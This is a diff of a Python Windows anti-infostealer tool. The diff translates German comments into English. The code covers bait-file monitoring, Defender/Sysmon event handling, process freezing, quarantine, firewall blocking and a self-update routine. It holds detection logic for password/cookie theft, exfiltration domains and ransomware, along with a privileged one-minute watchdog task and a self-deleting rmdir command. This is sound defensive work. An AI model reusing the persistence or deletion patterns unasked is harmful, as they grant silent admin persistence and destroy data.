     h = k32.CreateFileW(path, 0x80 | 0x00100000, 7, None, 3, 0x00200000 | (0x02000000 if is_dir else 0), None)
     if h is None or h == ctypes.c_void_p(-1).value:
         raise ctypes.WinError(ctypes.get_last_error())
@@ -1485,11 +1485,11 @@ def same_path(a, b):
 
 
 def quarantine_file(path):
-    """Beendetes Programm in den gesperrten Ordner verschieben. Rueckgabe: neuer Pfad oder None."""
+    """Move a killed program into the locked folder. Returns: new path or None."""
     if not SETTINGS["quarantine"] or not quarantine_ok(path):
         return None
     os.makedirs(QUARANTINE_DIR, exist_ok=True)
-    for _ in range(10):  # der beendete Prozess gibt die Datei erst nach einem Moment frei
+    for _ in range(10):  # the killed process releases the file only after a moment
         try:
             with pinned(path) as real:
                 if not same_path(real, path) or is_reparse(real) or not quarantine_ok(real):
@@ -1522,14 +1522,14 @@ def restore_file(qid):
         return "nicht gefunden"
     dst = item["path"]
     d = os.path.dirname(dst)
-    while d and os.path.dirname(d) != d:  # Junction koennte das Zurueckschreiben nach C:\Windows umlenken
+    while d and os.path.dirname(d) != d:  # a junction could redirect the write-back to C:\Windows
         if is_reparse(d):
             return "Zielordner ist eine Verknuepfung - nicht wiederhergestellt"
         d = os.path.dirname(d)
     if os.path.exists(dst):
         return "Am Originalort liegt schon eine Datei"
     os.makedirs(os.path.dirname(dst), exist_ok=True)
-    with pinned(os.path.dirname(dst), True) as real:  # Zielordner festhalten: kein Umlenken zwischen Pruefen und Schreiben
+    with pinned(os.path.dirname(dst), True) as real:  # pin the target folder: no redirect between check and write
         if not same_path(real, os.path.dirname(dst)):
             return "Zielordner ist eine Verknuepfung - nicht wiederhergestellt"
         if os.path.exists(dst):
@@ -1552,7 +1552,7 @@ def delete_quarantined(qid):
 
 
 def latest_release():
-    """(Tag, ZIP-URL, SHA256-URL) der neuesten GitHub-Version."""
+    """(tag, ZIP URL, SHA256 URL) of the newest GitHub release."""
     import urllib.request
     req = urllib.request.Request(f"https://api.github.com/repos/{GITHUB_REPO}/releases/latest",
                                  headers={"User-Agent": "BaitGuard", "Accept": "application/vnd.github+json"})
@@ -1566,7 +1566,7 @@ def latest_release():
 
 
 def install_update(zip_url, sha_url):
-    """ZIP laden, Pruefsumme vergleichen, entpacken, Hilfsskript ersetzt Program Files und startet neu."""
+    """Download ZIP, compare checksum, extract, helper script replaces Program Files and restarts."""
     import urllib.request, zipfile
     work = os.path.join(APP_DIR, "update")
     shutil.rmtree(work, ignore_errors=True)
@@ -1578,15 +1578,15 @@ def install_update(zip_url, sha_url):
     if file_sha256(z) != want:
         raise ValueError("Pruefsumme stimmt nicht - Update abgebrochen")
     with zipfile.ZipFile(z) as f:
-        for name in f.namelist():  # keine Pfade ausserhalb des Update-Ordners (../)
+        for name in f.namelist():  # no paths outside the update folder (../)
             if name.startswith(("/", "\\")) or ".." in name.replace("\\", "/").split("/"):
                 raise ValueError(f"unsicherer Pfad im ZIP: {name}")
         f.extractall(work)
     new = os.path.join(work, "BaitGuard")
     if not os.path.isfile(os.path.join(new, "BaitGuard.exe")):
         raise ValueError("BaitGuard.exe fehlt im Update")
-    # Die neue Version ersetzt sich selbst (eigenes Fenster, kein CMD). Sie laeuft aus dem admin-geschuetzten
-    # Update-Ordner und erbt die Admin-Rechte; run_updater() prueft den Ordner noch einmal.
+    # The new version replaces itself (own window, no CMD). It runs from the admin-protected
+    # update folder and inherits admin rights; run_updater() checks the folder once more.
     exe = os.path.join(new, "BaitGuard.exe")
     flags = subprocess.CREATE_NEW_PROCESS_GROUP
     try:
@@ -1596,7 +1596,7 @@ def install_update(zip_url, sha_url):
 
 
 def load_settings(data=None):
-    """settings.json -> SETTINGS. Unbekannte Schluessel oder falsche Werte: Standard behalten."""
+    """settings.json -> SETTINGS. Unknown keys or wrong values: keep the default."""
     data = load_json(SETTINGS_FILE, {}) if data is None else data
     SETTINGS.clear()
     SETTINGS.update(DEFAULT_SETTINGS)
@@ -1613,7 +1613,7 @@ def load_settings(data=None):
 
 def uninstall_baits():
     STOPPING.set()
-    with GUARD_LOCK:  # eine laufende Selbstpruefung erst fertig werden lassen (sie wuerde neu auslegen)
+    with GUARD_LOCK:  # let a running self-check finish first (it would place baits again)
         try:
             set_autostart(False)
         except Exception as e:
@@ -1629,35 +1629,35 @@ def uninstall_baits():
                 unaudit_store(path)
             except Exception as e:
                 log(f"Ueberwachung von {path} nicht entfernt: {e!r}")
-        unblock_internet()  # Firewall-Sperren nicht verwaist zuruecklassen
+        unblock_internet()  # do not leave firewall blocks orphaned
         try:
             set_audit(False)
         except Exception as e:
             log(f"auditpol zuruecksetzen fehlgeschlagen: {e}")
         shutil.rmtree(APP_DIR, ignore_errors=True)
-    if getattr(sys, "frozen", False):  # laufende .exe kann sich nicht selbst loeschen: kurz danach
+    if getattr(sys, "frozen", False):  # a running .exe cannot delete itself: shortly afterwards
         subprocess.Popen(f'"{sysexe("cmd.exe")}" /d /c ping -n 4 127.0.0.1 >nul & rmdir /s /q "{PROGRAM_DIR}"',
                          creationflags=subprocess.CREATE_NO_WINDOW)
 
 
 def set_autostart(enable):
-    """Geplante Aufgabe: bei jeder Anmeldung mit Admin-Rechten starten, ohne UAC-Abfrage.
-    Zweiter Ausloeser jede Minute = Waechter: wird BaitGuard beendet, laeuft es kurz danach wieder."""
+    """Scheduled task: start with admin rights at every logon, without UAC prompt.
+    Second trigger every minute = watchdog: if BaitGuard is killed, it runs again shortly after."""
     if enable:
         if getattr(sys, "frozen", False):
             action = f"New-ScheduledTaskAction -Execute '{os.path.join(PROGRAM_DIR, 'BaitGuard.exe')}'"
-        else:  # Entwicklungsmodus: Skript direkt (unsicherer, Dateien liegen im Benutzerordner)
+        else:  # development mode: script directly (less secure, files live in the user folder)
             pythonw = os.path.join(os.path.dirname(sys.executable), "pythonw.exe")
             action = (f"New-ScheduledTaskAction -Execute '{pythonw}' "
                       f"-Argument '\"{os.path.abspath(__file__)}\"'")
         import win32api
-        user = win32api.GetUserNameEx(2).replace("'", "''")  # aus dem Anmelde-Token, nicht aus %USERNAME% (HKCU)
+        user = win32api.GetUserNameEx(2).replace("'", "''")  # from the logon token, not from %USERNAME% (HKCU)
         ps = (f"$a={action};"
               f"$u='{user}';"
               "$t1=New-ScheduledTaskTrigger -AtLogOn -User $u;"
               "$t2=New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 1);"
               "$p=New-ScheduledTaskPrincipal -UserId $u -RunLevel Highest -LogonType Interactive;"
-              # ohne diese Settings beendet Windows die Aufgabe nach 72 h bzw. im Akkubetrieb
+              # without these settings Windows ends the task after 72 h or on battery
               "$s=New-ScheduledTaskSettingsSet -ExecutionTimeLimit 0 -AllowStartIfOnBatteries "
               "-DontStopIfGoingOnBatteries -MultipleInstances IgnoreNew -RestartCount 999 "
               "-RestartInterval (New-TimeSpan -Minutes 1);"
@@ -1665,7 +1665,7 @@ def set_autostart(enable):
               "-Settings $s -Force | Out-Null")
     else:
         ps = "Unregister-ScheduledTask -TaskName BaitGuard -Confirm:$false -ErrorAction SilentlyContinue"
-    # Zeitgrenze: haengt WMI (Aufgabenplanung laeuft darueber), darf der Start nicht ewig blockieren
+    # Time limit: if WMI hangs (task scheduler runs through it), startup must not block forever
     powershell(ps, ("Microsoft.PowerShell.Utility", "ScheduledTasks"), check=True, capture_output=True,
                creationflags=subprocess.CREATE_NO_WINDOW, timeout=60)
 
@@ -1679,7 +1679,7 @@ SEEN_MAX = [None]
 
 
 def mark_seen(dt):
-    """Bis hierhin ist alles gemeldet: beim naechsten Start nichts davon nachmelden."""
+    """Everything up to here is reported: replay none of it at the next start."""
     with SEEN_LOCK:
         if SEEN_MAX[0] is not None and dt <= SEEN_MAX[0]:
             return
@@ -1689,18 +1689,18 @@ def mark_seen(dt):
 
 
 class Watcher:
-    """Abonniert Security-Ereignisse live und friert jeden ein, der einen Koeder anfasst."""
-    # 4656 = Zugriff angefragt (auch VERWEIGERT), 4663 = Zugriff erfolgt, 4719 = Audit geaendert, 1102 = Log geloescht
+    """Subscribes to security events live and freezes anyone who touches a bait."""
+    # 4656 = access requested (also DENIED), 4663 = access done, 4719 = audit changed, 1102 = log cleared
     IDS = "EventID=4656 or EventID=4663 or EventID=4719 or EventID=1102"
     QUERY = f"*[System[({IDS})]]"
-    # Sysmon (optional): 1 = Prozessstart (ClickFix), 9 = Festplatte roh gelesen, 10 = Zugriff auf den
-    # BaitGuard-Prozess, 20 = WMI-Autostart, 22 = DNS-Abfrage (Telegram/Discord/Upload-Seiten),
-    # 11/26 = Datei angelegt/geloescht in Dokumente & Co. (Ransomware-Verhalten)
+    # Sysmon (optional): 1 = process start (ClickFix), 9 = raw disk read, 10 = access to the
+    # BaitGuard process, 20 = WMI autostart, 22 = DNS query (Telegram/Discord/upload sites),
+    # 11/26 = file created/deleted in Documents & co. (ransomware behavior)
     SYSMON_IDS = "EventID=1 or EventID=9 or EventID=10 or EventID=11 or EventID=20 or EventID=22 or EventID=26"
     SYSMON_QUERY = f"*[System[({SYSMON_IDS})]]"
-    # Defender: 1116 Schadsoftware gefunden, 5001 Echtzeitschutz aus, 5007 Einstellung/Ausnahme geaendert,
-    # 5010/5012 Scan aus, 5013 Manipulationsschutz hat einen Abschalt-Versuch blockiert, 1015 verdaechtiges
-    # Verhalten, 1117 entfernt, 1118/1119 Entfernen fehlgeschlagen, 1121 Angriffsflaechen-Regel hat blockiert
+    # Defender: 1116 malware found, 5001 real-time protection off, 5007 setting/exclusion changed,
+    # 5010/5012 scan off, 5013 tamper protection blocked a disable attempt, 1015 suspicious
+    # behavior, 1117 removed, 1118/1119 removal failed, 1121 attack surface rule blocked
     DEFENDER_IDS = ("EventID=1116 or EventID=5001 or EventID=5007 or EventID=5010 or EventID=5012 or EventID=5013"
                     " or EventID=1015 or EventID=1117 or EventID=1118 or EventID=1119 or EventID=1121")
 
@@ -1708,30 +1708,30 @@ class Watcher:
         self.q = out_queue
         self.own_pid = os.getpid()
         self.seen = {}
-        self.replay_after = None  # Nachmelden: alles bis hierhin wurde schon live gemeldet
-        self.planned_stop = False  # zuletzt geplant beendet (Setup/Update/Nutzer): dessen Prozesszugriff nicht nachmelden
+        self.replay_after = None  # replay: everything up to here was already reported live
+        self.planned_stop = False  # last stop was planned (setup/update/user): do not replay its process access
         self.paths, self.ids = set(), set()
         self.sub = self.sysmon_sub = self.defender_sub = self.ps_sub = None
         self.sysmon_alive = True
         self.broken = False
-        self.raw_logged = set()  # Programme, deren Festplatten-Rohzugriff schon mitgeschrieben ist
-        self.counts, self.counts_t = {}, time.time()  # Ereignisse je Art: zeigt im Protokoll, was CPU kostet
-        self.stores = []  # [(pfad_klein, name)] echte Passwort-Speicher mit Lese-Ueberwachung
-        self.once = {}  # Schluessel -> Zeit: nur einmal melden (pro PID, Pfad, Domain ...)
-        self.ps_parts = {}  # ScriptBlockId -> {Teilnummer: Text}: lange Skripte kommen in Teilen
-        self.ransom = {}  # pid -> Zeitpunkte verdaechtiger Datei-Aenderungen
+        self.raw_logged = set()  # programs whose raw disk access is already logged
+        self.counts, self.counts_t = {}, time.time()  # events per type: shows in the log what costs CPU
+        self.stores = []  # [(path_lower, name)] real password stores with read auditing
+        self.once = {}  # key -> time: report only once (per PID, path, domain ...)
+        self.ps_parts = {}  # ScriptBlockId -> {part number: text}: long scripts come in parts
+        self.ransom = {}  # pid -> times of suspicious file changes
 
     def update(self, state):
         paths = {s["path"].lower() for s in state} | {s["root"].lower() for s in state if s.get("root")}
         ids = {tuple(i) for s in state for i in s.get("ids", [])}
-        self.paths, self.ids = paths, ids  # neue Objekte zuweisen: der Callback-Thread liest parallel
+        self.paths, self.ids = paths, ids  # assign new objects: the callback thread reads in parallel
 
     def is_bait(self, object_name):
         if not object_name:
             return False
         if object_name.lower() in self.paths:
             return True
-        return file_ident(object_name) in self.ids  # verschoben, Hardlink, Schattenkopie
+        return file_ident(object_name) in self.ids  # moved, hardlink, shadow copy
 
     def start(self):
         import win32evtlog
@@ -1741,13 +1741,13 @@ class Watcher:
             self.sysmon_sub = win32evtlog.EvtSubscribe(SYSMON_CHANNEL, win32evtlog.EvtSubscribeToFutureEvents,
                                                        Query=self.SYSMON_QUERY, Callback=self._on_event)
         except Exception:
-            self.sysmon_sub = None  # Sysmon nicht installiert
+            self.sysmon_sub = None  # Sysmon not installed
         try:
             self.defender_sub = win32evtlog.EvtSubscribe(DEFENDER_CHANNEL, win32evtlog.EvtSubscribeToFutureEvents,
                                                          Query=f"*[System[({self.DEFENDER_IDS})]]",
                                                          Callback=self._on_event)
         except Exception:
-            self.defender_sub = None  # anderer Virenscanner statt Defender
+            self.defender_sub = None  # other antivirus instead of Defender
         try:
             self.ps_sub = win32evtlog.EvtSubscribe(PS_CHANNEL, win32evtlog.EvtSubscribeToFutureEvents,
                                                    Query="*[System[(EventID=4104)]]", Callback=self._on_event)
@@ -1755,7 +1755,7 @@ class Watcher:
             self.ps_sub = None
 
     def replay_since(self, since):
-        """Zugriffe nachmelden, die passiert sind, waehrend BaitGuard nicht lief."""
+        """Replay accesses that happened while BaitGuard was not running."""
         import win32evtlog
         self.replay_after = since
         when = f"TimeCreated[@SystemTime>='{utc_stamp(since)}']"
@@ -1772,19 +1772,19 @@ class Watcher:
                 for evt in batch:
                     try:
                         self._process(win32evtlog.EvtRender(evt, win32evtlog.EvtRenderEventXml), live=False)
-                    except Exception as e:  # ein kaputtes Ereignis darf das Nachmelden nicht abbrechen
+                    except Exception as e:  # a broken event must not abort the replay
                         log(f"Fehler beim Nachmelden: {e!r}")
 
     def _on_event(self, action, _ctx, evt):
         import win32evtlog
         if action == win32evtlog.EvtSubscribeActionError:
-            self.broken = True  # guard_loop abonniert neu
+            self.broken = True  # guard_loop subscribes again
             return
         if action != win32evtlog.EvtSubscribeActionDeliver:
             return
         try:
             self._process(win32evtlog.EvtRender(evt, win32evtlog.EvtRenderEventXml), live=True)
-        except Exception as e:  # Callback darf nie sterben, sonst endet die Ueberwachung
+        except Exception as e:  # callback must never die, otherwise monitoring ends
             log(f"Fehler im Ereignis-Handler: {e!r}")
 
     def _process(self, xml_text, live):
@@ -1796,10 +1796,10 @@ class Watcher:
             log("Ereignisse (10 min): " + ", ".join(f"{n} x {k}" for k, n in top))
             self.counts, self.counts_t = {}, time.time()
         if not live and self.replay_after and ev["time"] and ev["time"] <= self.replay_after:
-            return  # schon live gemeldet (Abfrage rundet auf ganze Sekunden ab)
+            return  # already reported live (query rounds down to whole seconds)
         if ev["provider"] == DEFENDER_PROVIDER:
             problem = defender_problem(ev)
-            # 1121 meldet dieselbe blockierte Datei oft im Sekundentakt
+            # 1121 often reports the same blocked file every second
             if problem and (ev["id"] != 1121 or self._once(("1121", ev["data"].get("Path", "").lower()), 3600)):
                 self.report("Windows Defender", problem, alarm=ev["id"] not in (1117, 1121))
             return
@@ -1809,7 +1809,7 @@ class Watcher:
             return
         if ev["id"] == 4719 and FILE_SYSTEM_AUDIT.lower() in xml_text.lower():
             if own_audit_change(ev["time"]):
-                return  # BaitGuard hat die Ueberwachung selbst eingeschaltet
+                return  # BaitGuard turned on auditing itself
             self.report("Windows-Dateiueberwachung", "wurde geaendert (evtl. abgeschaltet)")
             return
         if ev["id"] == 1102:
@@ -1820,7 +1820,7 @@ class Watcher:
             return
         if ev["id"] in (4656, 4663):
             store = store_hit(ev["object"], self.stores)
-            if store:  # vor is_bait: Browser lesen staendig, file_ident pro Ereignis waere teuer
+            if store:  # before is_bait: browsers read constantly, file_ident per event would be expensive
                 if ev["id"] == 4663 and SETTINGS["guard_stores"]:
                     self._store_read(ev, store, live)
                 return
@@ -1831,32 +1831,32 @@ class Watcher:
 
     def _sysmon(self, ev, live):
         proc = ev["process"].lower()
-        # Installierte Programme (Program Files, nur Admins schreiben dort) lesen SMART-Daten roh (L-Connect,
-        # HWiNFO) oder haengen sich in alle Prozesse (Windhawk). Koeder-Zugriffe werden trotzdem eingefroren.
-        # Sonst nur signierte: manche Installer lassen Unterordner fuer alle beschreibbar. Ereignis 10 (Zugriff auf
-        # BaitGuard) bleibt frei: ohne Admin-Rechte bekommt dort ohnehin niemand Zugriff, Overlays/Injektoren schon.
+        # Installed programs (Program Files, only admins write there) read SMART data raw (L-Connect,
+        # HWiNFO) or hook into all processes (Windhawk). Bait accesses are still frozen.
+        # Otherwise only signed ones: some installers leave subfolders writable for all. Event 10 (access to
+        # BaitGuard) stays allowed: without admin rights nobody gets access there anyway, overlays/injectors do.
         if ev["id"] != 1 and proc.startswith(ADMIN_PREFIXES) and (ev["id"] == 10 or proc.startswith(WIN_PREFIX) or is_signed(ev["process"])):
-            return  # Prozessstart trotzdem pruefen: pwsh.exe liegt in Program Files
+            return  # check process start anyway: pwsh.exe lives in Program Files
         if ev["id"] in (11, 26):
             self._ransom(ev, live)
             return
         if ev["id"] == 9:
-            # Rohzugriff nur mitschreiben, nie einfrieren: Windows (SearchHost, WmiPrvSE) und Spiele-Anti-Cheat
-            # (Roblox, EasyAntiCheat) tun das staendig. Passwort-Diebe lesen Dateien normal -> Koeder greifen.
+            # Only log raw access, never freeze: Windows (SearchHost, WmiPrvSE) and game anti-cheat
+            # (Roblox, EasyAntiCheat) do this constantly. Password thieves read files normally -> baits catch them.
             if live and proc not in self.raw_logged:
                 self.raw_logged.add(proc)
                 log(f"Info: {ev['process']} liest die Festplatte roh ({ev['data'].get('Device')})")
         elif ev["id"] == 10:
             if not live and self.planned_stop:
-                return  # Setup/Update hat das alte BaitGuard beendet (clean_exit liegt im Admin-Ordner)
+                return  # setup/update killed the old BaitGuard (clean_exit lives in the admin folder)
             if not int(ev["data"].get("GrantedAccess") or "0", 0) & DANGEROUS_PROC_ACCESS:
                 return
             if in_system_dir(proc):
-                return  # csrss, svchost (UAC-Dienst), lsass oeffnen jeden neuen Prozess mit vollen Rechten
+                return  # csrss, svchost (UAC service), lsass open every new process with full rights
             if classify(ev["process"], ev["pid"], self.own_pid) == "signed":
-                return  # Anti-Cheat (Roblox, EAC) und Overlays oeffnen alle Prozesse - kein Alarm
+                return  # anti-cheat (Roblox, EAC) and overlays open all processes - no alarm
             if is_updater(ev["pid"], ev["process"]):
-                return  # eigener Updater beendet die alte Version
+                return  # own updater kills the old version
             ev["object"] = "BaitGuard"
             self._act(ev, "versucht BaitGuard zu beenden/anzuhalten/zu manipulieren", live)
         elif ev["id"] == 1:
@@ -1879,8 +1879,8 @@ class Watcher:
         elif ev["id"] == 22 and SETTINGS["guard_dns"]:
             domain = ev["data"].get("QueryName", "")
             dl = domain.lower().rstrip(".")
-            # DNS allein ist ein schwaches Signal (Launcher/Mods laden von Discord-CDN, Paste-Diensten):
-            # nie einfrieren, Discord nur protokollieren; "<unknown process>" kann eine wiederverwendete PID sein
+            # DNS alone is a weak signal (launchers/mods load from Discord CDN, paste services):
+            # never freeze, only log Discord; "<unknown process>" can be a reused PID
             bad = (not proc.startswith("<") and not os.path.basename(proc).startswith("python")
                    and os.path.basename(proc) not in SCRIPT_HOSTS and not in_system_dir(proc)
                    and not any(dl == s or dl.endswith("." + s) for s in IP_LOOKUP + ("discord.com", "discordapp.com"))
@@ -1893,7 +1893,7 @@ class Watcher:
                 log(f"Info: {ev['process']} (PID {ev['pid']}) fragt {domain} ab")
 
     def _ransom(self, ev, live):
-        """Viele Dokumente in kurzer Zeit geloescht oder als "name.docx.xyz" neu angelegt -> einfrieren."""
+        """Many documents deleted in a short time or newly created as "name.docx.xyz" -> freeze."""
         if not live or not SETTINGS["guard_ransom"]:
             return
         path = ev["data"].get("TargetFilename", "")
@@ -1902,7 +1902,7 @@ class Watcher:
         now = time.time()
         times = [t for t in self.ransom.get(ev["pid"], []) if now - t < RANSOM_WINDOW] + [now]
         self.ransom[ev["pid"]] = times
-        if len(self.ransom) > 200:  # nicht endlos wachsen
+        if len(self.ransom) > 200:  # do not grow forever
             self.ransom = {k: v for k, v in self.ransom.items() if now - v[-1] < RANSOM_WINDOW}
         if len(times) >= RANSOM_LIMIT:
             self.ransom.pop(ev["pid"], None)
@@ -1911,17 +1911,17 @@ class Watcher:
                           "- Ransomware?", live)
 
     def _store_read(self, ev, store, live):
-        """Lesezugriff auf einen echten Passwort-/Cookie-Speicher (nicht Koeder)."""
+        """Read access to a real password/cookie store (not a bait)."""
         proc = ev["process"].lower()
         name = os.path.basename(proc)
         if name in SCRIPT_HOSTS:
             if classify(ev["process"], ev["pid"], self.own_pid) == "freeze" and self._once(("store", ev["pid"])):
-                # nicht einfrieren: koennte dein eigenes Skript sein (Bot, Claude Code)
+                # do not freeze: could be your own script (bot, Claude Code)
                 self.report(f"{name} (PID {ev['pid']})", f"liest echte Passwoerter/Cookies von {store} - NICHT "
                             "eingefroren (Skript-Programm). Warst du es nicht: Programm beenden und PC scannen")
             return
-        # Windows-Dienste und installierte Programme (nur Admins schreiben dort) duerfen; Diebe laufen aus dem Benutzerordner
-        # (signierter Lader + fremde DLL: signiert reicht dort nur fuers eigene Programm; Fishstrap liest das Roblox-Cookie)
+        # Windows services and installed programs (only admins write there) may; thieves run from the user folder
+        # (signed loader + foreign DLL: signed only counts for its own program there; Fishstrap reads the Roblox cookie)
         decision = classify(ev["process"], ev["pid"], self.own_pid)
         local = os.environ.get("LOCALAPPDATA", "").lower()
         if (decision in ("ignore", "alert") or decision == "signed" and name in STORE_OWNERS.get(store, ())
@@ -1935,11 +1935,11 @@ class Watcher:
             self._act(ev, f"liest echte Passwoerter/Cookies von {store}", live)
 
     def _ps_block(self, ev, xml_text, live):
-        """PowerShell-Skriptblock (4104): lange Skripte kommen in Teilen, erst vollstaendig pruefen."""
+        """PowerShell script block (4104): long scripts come in parts, check only when complete."""
         d = ev["data"]
         bid, total = d.get("ScriptBlockId", ""), int(d.get("MessageTotal") or 1)
         text = d.get("ScriptBlockText", "")
-        # shortcut: Riesen-Skripte (>100 Teile) nur teilweise geprueft, Speicher bleibt klein
+        # shortcut: huge scripts (>100 parts) only partly checked, memory stays small
         if 1 < total <= 100:
             parts = self.ps_parts.setdefault(bid, {})
             parts[int(d.get("MessageNumber") or 1)] = text
@@ -1969,12 +1969,12 @@ class Watcher:
         self._act(ev, "PowerShell-Skript stiehlt Passwoerter/Cookies und sendet sie ins Internet", live)
 
     def _once(self, key, ttl=None):
-        """Erstes Mal (bzw. erstes Mal seit ttl Sekunden) fuer diesen Schluessel?"""
+        """First time (or first time in ttl seconds) for this key?"""
         now = time.time()
         last = self.once.get(key)
         if last is not None and (ttl is None or now - last < ttl):
             return False
-        if len(self.once) > 5000:  # nicht endlos wachsen
+        if len(self.once) > 5000:  # do not grow forever
             self.once = {}
         self.once[key] = now
         return True
@@ -1990,7 +1990,7 @@ class Watcher:
         decision = classify(ev["process"], ev["pid"], self.own_pid)
         if decision == "ignore":
             return
-        if decision == "signed" and is_allowed(ev["process"]):  # nur verifizierte Apps, nie einfrierbare
+        if decision == "signed" and is_allowed(ev["process"]):  # only verified apps, never freezable ones
             if self._once(("allowed", ev["process"].lower(), what), ttl=3600):
                 log(f"Info: {ev['process']} hat {ev['object']} {what} (immer erlaubt)")
             return
@@ -1999,16 +1999,16 @@ class Watcher:
         key = (ev["pid"], what)
         last = self.seen.get(key)
         if live and last and (now - last).total_seconds() < 10:
-            return  # ein Programm greift meist mehrfach zu: nur einmal melden
+            return  # a program usually accesses several times: report only once
         self.seen[key] = now
-        if len(self.seen) > 1000:  # nicht endlos wachsen
+        if len(self.seen) > 1000:  # do not grow forever
             self.seen = {k: v for k, v in self.seen.items() if (now - v).total_seconds() < 60}
         if not live:
             action = "nachgemeldet (BaitGuard lief nicht)"
         elif decision == "freeze" and SETTINGS["reaction"] == "warn":
             action = "nur gewarnt (Einstellung)"
         elif decision == "freeze" and SETTINGS["reaction"] == "kill":
-            starters = droppers(ev["pid"], self.own_pid)  # vor dem Beenden: danach ist der Elternteil nicht mehr ablesbar
+            starters = droppers(ev["pid"], self.own_pid)  # before killing: afterwards the parent can no longer be read
             DROPPERS[ev["pid"]] = [d for d, _ in starters]
             kill_tree(ev["pid"])
             action = "BEENDET" + "".join(f" + Starter beendet: {os.path.basename(x)}" for _, x in starters)
@@ -2017,7 +2017,7 @@ class Watcher:
         elif decision == "freeze":
             action = freeze(ev["pid"])
             if action == "EINGEFROREN" and SETTINGS["block_internet"] and fw_blockable(ev["process"]):
-                # netsh braucht ~0,3 s: im Hintergrund, sonst wartet bei vielen Angreifern jeder auf den vorigen
+                # netsh needs ~0.3 s: in the background, otherwise with many attackers each waits for the previous one
                 threading.Thread(target=self._block_net, args=(ev["pid"], ev["process"]), daemon=True).start()
                 action += " + Internet gesperrt"
             if action.startswith("EINGEFROREN"):
@@ -2029,8 +2029,8 @@ class Watcher:
                         log(f"Starter von PID {ev['pid']} mit eingefroren: {exe} (PID {d})")
                         threading.Thread(target=scan_offender, args=(self, d, exe), daemon=True).start()
         elif os.path.basename(ev["process"].lower()) == "explorer.exe" and ev["mask"] & READ_DATA:
-            # Explorer selbst liest keine Dateiinhalte -> vermutlich eingeschleuster Code.
-            # Einfrieren wuerde den Desktop lahmlegen; Neustart wirft den Fremdcode raus.
+            # Explorer itself does not read file contents -> probably injected code.
+            # Freezing would cripple the desktop; a restart throws the foreign code out.
             threading.Thread(target=restart_explorer, args=(ev["pid"],), daemon=True).start()
             action = "Explorer neu gestartet (Fremdcode entfernt)"
         elif decision == "signed":
@@ -2044,12 +2044,12 @@ class Watcher:
         self.q.put(ev)
         if live and ev["time"]:
             try:
-                mark_seen(ev["time"])  # sonst meldet ein Neustart kurz danach denselben Zugriff noch mal
+                mark_seen(ev["time"])  # otherwise a restart shortly after reports the same access again
             except OSError:
                 pass
 
     def report(self, obj, what, alarm=True):
-        """Meldung ohne einfrierbaren Prozess. alarm=False: nur Info (Schild bleibt gruen)."""
+        """Message without a freezable process. alarm=False: info only (shield stays green)."""
         if not alarm and not SETTINGS["log_info"]:
             return
         log(f"{'MANIPULATION' if alarm else 'INFO'}: {obj} {what}")
@@ -2059,12 +2059,12 @@ class Watcher:
 
 
 def own_audit_change(t):
-    """Stammt ein 4719 (Audit geaendert) von BaitGuard selbst? Zeitfenster um das eigene Setzen."""
+    """Does a 4719 (audit changed) come from BaitGuard itself? Time window around our own set."""
     return t is not None and any(-5 <= (t - c).total_seconds() <= 60 for c in OWN_AUDIT_CHANGES)
 
 
 def defender_problem(ev):
-    """Defender-Ereignis -> Warntext, oder None wenn harmlos."""
+    """Defender event -> warning text, or None if harmless."""
     d, i = ev["data"], ev["id"]
     threat, where = d.get("Threat Name") or "?", d.get("Path") or "?"
     if i == 1116:
@@ -2095,9 +2095,9 @@ def defender_problem(ev):
 
 
 def defender_scan(path=None):
-    """Datei (ohne Pfad: Schnellscan des PCs) mit Defender pruefen. Defender stellt Funde unter
-    Quarantaene. True = Schadsoftware gefunden, False = sauber, None = nicht moeglich."""
-    if path is not None:  # relative Namen nie dem Arbeitsordner ueberlassen (BaitGuard laeuft in System32)
+    """Scan a file (without path: quick scan of the PC) with Defender. Defender quarantines
+    findings. True = malware found, False = clean, None = not possible."""
+    if path is not None:  # never leave relative names to the working folder (BaitGuard runs in System32)
         path = next((c for c in target_candidates(path) if os.path.isfile(c)), None)
         if path is None:
             return None
@@ -2109,13 +2109,13 @@ def defender_scan(path=None):
                            creationflags=subprocess.CREATE_NO_WINDOW)
     except (OSError, subprocess.TimeoutExpired):
         return None
-    if b"CmdTool: Failed" in r.stdout + r.stderr:  # Exit 2 heisst auch "Fehler" (z. B. Datei nicht gefunden)
+    if b"CmdTool: Failed" in r.stdout + r.stderr:  # exit 2 also means "error" (e.g. file not found)
         return None
     return {0: False, 2: True}.get(r.returncode)
 
 
 def scan_offender(watcher, pid, exe):
-    """Eingefrorenes Programm von Defender pruefen lassen. Bestaetigte Schadsoftware wird beendet."""
+    """Let Defender scan a frozen program. Confirmed malware is killed."""
     if defender_scan(exe):
         try:
             kill_tree(pid)
@@ -2126,7 +2126,7 @@ def scan_offender(watcher, pid, exe):
 
 
 def after_kill(watcher, exe):
-    """Beendetes Programm wegsperren und von Defender pruefen lassen."""
+    """Lock away a killed program and let Defender scan it."""
     try:
         dest = quarantine_file(exe)
     except OSError as e:
@@ -2137,21 +2137,21 @@ def after_kill(watcher, exe):
 
 
 FW_PREFIX = "BaitGuard-Sperre "
-FW_BLOCKED = {}  # pid -> exe, damit "Das war ich - fortsetzen" die Sperre wieder aufhebt
+FW_BLOCKED = {}  # pid -> exe, so that "That was me - resume" lifts the block again
 
 
 def fw_blockable(exe):
-    """Die Sperre gilt fuer die ganze Programmdatei und bleibt nach dem Beenden: bei PowerShell, Python, tar ...
-    wuerde sie jedes andere Skript mit sperren. Die werden nur eingefroren (eingefroren sendet nichts)."""
+    """The block applies to the whole program file and stays after killing: for PowerShell, Python, tar ...
+    it would block every other script too. Those are only frozen (frozen sends nothing)."""
     return os.path.basename((exe or "").lower()) not in SCRIPT_HOSTS
 
 
 def block_internet(exe):
-    """Windows-Firewall-Regel: dieses Programm darf nichts mehr senden oder empfangen
-    (falls es doch etwas erbeutet hat, kommt es nicht raus). Bleibt auch nach 'Beenden' bestehen."""
+    """Windows Firewall rule: this program may no longer send or receive anything
+    (if it did grab something, it does not get out). Stays even after 'Kill'."""
     if not exe or not os.path.isfile(exe):
         return False
-    unblock_internet(exe)  # keine doppelten Regeln
+    unblock_internet(exe)  # no duplicate rules
     ok = True
     for direction in ("out", "in"):
         r = subprocess.run([sysexe("netsh.exe"), "advfirewall", "firewall", "add", "rule", f"name={FW_PREFIX}{exe}",
@@ -2162,7 +2162,7 @@ def block_internet(exe):
 
 
 def unblock_internet(exe=None):
-    """Eine Sperre aufheben, oder ohne exe alle BaitGuard-Sperren."""
